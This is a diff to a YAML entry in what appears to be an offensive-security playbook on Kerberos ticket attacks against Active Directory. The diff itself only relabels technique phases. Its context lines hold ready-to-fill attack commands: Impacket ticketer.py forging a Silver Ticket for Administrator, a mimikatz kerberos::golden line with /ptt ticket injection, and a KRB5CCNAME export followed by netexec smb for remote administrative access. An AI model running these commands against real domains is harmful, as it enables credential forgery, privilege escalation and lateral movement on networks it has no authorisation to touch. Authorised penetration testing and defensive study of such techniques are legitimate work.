@@ -1,5 +1,6 @@
 id: kerberos-tickets
 title: Kerberos Tickets (Golden, Silver & Pass-the-Ticket)
+kind: service
 category: ad
 description: Deep exploitation guide for forging Golden Tickets (krbtgt), Silver Tickets (CIFS, HTTP, MSSQL, HOST, WSMAN), Pass-the-Ticket injection, and lateral movement using forged TGS/TGT tickets.
 triggers:
@@ -18,7 +19,7 @@ tags:
 techniques:
   - id: kerb-silver-ticket-impacket
     title: Forge Silver Ticket for Target Service (Impacket ticketer.py)
-    phase: exploitation
+    phase: foothold
     purpose: Forge an offline Kerberos Service Ticket (TGS) using the target service account NTLM/AES hash to access specific service (CIFS, HTTP, MSSQL) without contacting DC.
     commands:
       - cmd: ticketer.py -nthash {{HASH}} -domain-sid {{DOMAIN_SID|S-1-5-21-...}} -domain {{DOMAIN|corp.local}} -spn cifs/{{TARGET_HOST|dc.corp.local}} -user-id 500 Administrator
@@ -40,7 +41,7 @@ techniques:
       - persistence
   - id: kerb-silver-ticket-mimikatz
     title: Forge Silver Ticket & Inject via Mimikatz (Windows)
-    phase: exploitation
+    phase: foothold
     purpose: Generate a Silver Ticket in memory on a Windows compromised host and immediately inject it into the current logon session (Pass-the-Ticket).
     commands:
       - cmd: mimikatz.exe "kerberos::golden /domain:{{DOMAIN|corp.local}} /sid:{{DOMAIN_SID|S-1-5-21-...}} /target:{{TARGET_HOST|dc.corp.local}} /service:cifs /rc4:{{HASH}} /user:Administrator /ptt" exit
@@ -84,7 +85,7 @@ techniques:
       - persistence
   - id: kerb-pass-the-ticket-linux
     title: Pass-the-Ticket (PTT) Execution on Linux
-    phase: exploitation
+    phase: foothold
     purpose: Export the forged or extracted `.ccache` ticket into the Linux environment variable `KRB5CCNAME` and execute remote administrative commands.
     commands:
       - cmd: export KRB5CCNAME=Administrator.ccache && netexec smb {{TARGET_HOST|dc.corp.local}} -k --use-kcache
